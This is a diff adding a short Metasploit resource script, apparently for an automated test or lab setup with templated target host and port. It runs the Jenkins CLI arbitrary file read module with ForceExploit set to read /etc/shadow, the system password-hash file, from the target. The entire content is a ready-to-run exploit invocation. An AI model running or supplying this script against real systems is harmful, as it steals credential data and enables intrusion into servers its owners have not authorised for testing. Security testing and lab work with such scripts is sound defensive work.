@@ -1,0 +1,7 @@
+use auxiliary/gather/jenkins_cli_ampersand_arbitrary_file_read
+set RHOSTS <%= ENV['TARGET_IP'] %>
+set RPORT <%= ENV['TARGET_PORT'] %>
+set FILE_PATH /etc/shadow
+set ForceExploit true
+run
+exit -y
